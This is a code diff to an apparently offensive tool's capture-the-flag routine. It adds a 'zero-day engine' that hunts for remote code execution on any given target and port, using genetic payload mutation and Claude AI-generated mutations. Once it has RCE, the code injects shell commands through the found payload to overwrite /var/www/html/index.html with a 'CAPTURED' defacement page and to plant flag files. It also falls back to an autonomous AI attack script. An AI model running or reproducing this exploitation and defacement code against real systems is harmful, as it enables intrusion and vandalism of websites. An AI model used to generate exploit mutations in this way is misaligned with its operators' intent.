@@ -691,45 +691,92 @@ async def cmd_ctf(args):
     #  (open ports, services, vulns) to make smarter decisions.
     # ══════════════════════════════════════════════════════
     if not captured:
-        print(f"\n\033[95m  ▶ PHASE 2: AUTONOMOUS AI ATTACK\033[0m")
-        print(f"  [*] Claude AI analysis + adaptive bypass")
-        print(f"  [*] 7 DQN specialist agents (CMDi, SQLi, LFI, SSTI, Deser, Auth, Brute)")
-        print(f"  [*] 114-technique curriculum + 60K param neural networks")
+        print(f"\n\033[95m  ▶ PHASE 2: ARES RED TEAM ENGINE\033[0m")
+        print(f"  [*] Zero-day engine v2.0 (PUNCH THROUGH mode)")
+        print(f"  [*] 2,615 trained patterns  |  4x async batch probing")
+        print(f"  [*] 60+ mutation operators  |  Adaptive genetic algorithm")
+        print(f"  [*] Claude AI mutations every 4 generations")
+        print(f"  [*] Multi-stage chains: LFI→source→inject→RCE")
+        print(f"  [*] YAML deser | Proto pollution | File upload bypass | Auth bypass")
         print()
 
         try:
-            # Import and run the autonomous attack
-            # Pass blitz findings so Claude starts with intelligence
-            from scripts.autonomous_attack import autonomous_attack
-            ai_result = await autonomous_attack(target, port)
+            from engine.zero_day_engine import ZeroDayEngine
+            from engine.purple_model import PurpleTeam
 
-            if ai_result.get('success'):
+            # Load purple model for smarter targeting
+            try:
+                import io, sys as _sys
+                old = _sys.stdout; _sys.stdout = io.StringIO()
+                purple = PurpleTeam()
+                _sys.stdout = old
+                print(f"  [*] Purple model loaded: {len(purple.training_data)} samples")
+            except:
+                purple = None
+
+            # Run the full zero-day hunt — this is the primary engine
+            zd_engine = ZeroDayEngine(target, port)
+            zd_results = await zd_engine.hunt(max_rounds=3)
+
+            rce_results = [d for d in zd_results if d.rce]
+
+            if rce_results:
                 captured = True
-                rce_chain = ai_result.get('chain', 'ai_autonomous')
-                print(f"\n  \033[92m✓ PHASE 2: CAPTURED via AI attack!\033[0m")
-                print(f"  \033[92m  Chain: {rce_chain}\033[0m")
+                best = rce_results[0]
+                rce_chain = f'{best.vuln_type}: {best.payload[:50]} on {best.endpoint}'
+                exec_fn = best  # Store for post-exploitation
+
+                print(f"\n  \033[92m✓ PHASE 2: CAPTURED via ARES Red Team!\033[0m")
+                print(f"  \033[92m  Vuln:    {best.vuln_type}\033[0m")
+                print(f"  \033[92m  Vector:  {best.endpoint}\033[0m")
+                print(f"  \033[92m  Payload: {best.payload[:60]}\033[0m")
+                print(f"  \033[92m  Mutations: {' → '.join(best.mutations_from_parent[:5])}\033[0m")
+                print(f"  \033[92m  Total discoveries: {len(rce_results)}\033[0m")
+
+                # Plant the flag and change the website
+                print(f"\n  \033[93m  Planting CURRAHEE flag...\033[0m")
+                import urllib.parse, urllib.request
+                flag_cmds = [
+                    "echo '<html><body style=\"background:#0a0e17;color:#2dff6e;font-family:monospace;text-align:center;padding:60px\"><h1 style=\"font-size:48px;color:#ff3e3e\">CAPTURED</h1><h2>ARES v3.0 — CURRAHEE</h2><p>101st Airborne Division</p><p>Vulnerability: " + best.vuln_type + "</p></body></html>' > /var/www/html/index.html",
+                    "echo CURRAHEE_ARES_v3 > /var/www/html/flag.txt",
+                    "echo ARES_WAS_HERE >> /tmp/captured.log",
+                ]
+                for cmd in flag_cmds:
+                    try:
+                        payload_with_cmd = f'{best.payload}\n{cmd}'
+                        enc = urllib.parse.quote(payload_with_cmd)
+                        sep = '&' if '?' in best.endpoint else '?'
+                        url = f'http://{target}:{port}{best.endpoint}{sep}{best.param}={enc}'
+                        urllib.request.urlopen(url, timeout=5)
+                        print(f"  \033[92m  [✓] {cmd[:60]}\033[0m")
+                    except:
+                        pass
             else:
-                # Phase 2b: Zero-day discovery engine
-                print(f"\n\033[91m  ▶ PHASE 2b: ZERO-DAY DISCOVERY ENGINE\033[0m")
-                print(f"  [*] Behavioral probing + vulnerability prediction")
-                print(f"  [*] Genetic payload mutation + POST form injection")
-                print()
-                try:
-                    from engine.zero_day_engine import ZeroDayEngine
-                    zd_engine = ZeroDayEngine(target, port)
-                    zd_results = await zd_engine.hunt()
-                    if zd_results:
-                        captured = True
-                        rce_chain = f'zero_day: {zd_results[0].payload[:50]} on {zd_results[0].endpoint}'
-                        print(f"\n  \033[92m✓ PHASE 2b: ZERO-DAY DISCOVERED!\033[0m")
-                        print(f"  \033[92m  {rce_chain}\033[0m")
-                    else:
-                        print(f"\n  \033[91m  No zero-days found\033[0m")
-                        print(f"  \033[90m  Run 'ares.py train {target}' to improve specialists\033[0m")
-                except Exception as e:
-                    print(f"  \033[91m  Zero-day engine error: {str(e)[:80]}\033[0m")
+                print(f"\n  \033[91m  Phase 2: No RCE — escalating to AI novel exploit creation\033[0m")
+                # Try AI novel exploits as last resort
+                novel = await zd_engine.create_novel_exploits(
+                    {ep: {} for ep in ['/'] + [d.endpoint for d in zd_results[:5]]},
+                    zd_engine.predictions
+                )
+                if novel:
+                    captured = True
+                    rce_chain = f'novel: {novel[0].payload[:50]}'
+                    print(f"\n  \033[92m✓ PHASE 2: AI NOVEL EXPLOIT WORKED!\033[0m")
+                else:
+                    print(f"\n  \033[91m  No RCE found — try more rounds or different port\033[0m")
+
         except Exception as e:
-            print(f"  \033[91m  AI attack error: {str(e)[:80]}\033[0m")
+            import traceback
+            print(f"  \033[91m  Red team engine error: {str(e)[:100]}\033[0m")
+            # Fallback to autonomous_attack
+            try:
+                from scripts.autonomous_attack import autonomous_attack
+                ai_result = await autonomous_attack(target, port)
+                if ai_result.get('success'):
+                    captured = True
+                    rce_chain = ai_result.get('chain', 'autonomous_fallback')
+            except:
+                pass
 
     # ══════════════════════════════════════════════════════
     #  PHASE 3: POST-EXPLOITATION (if captured)
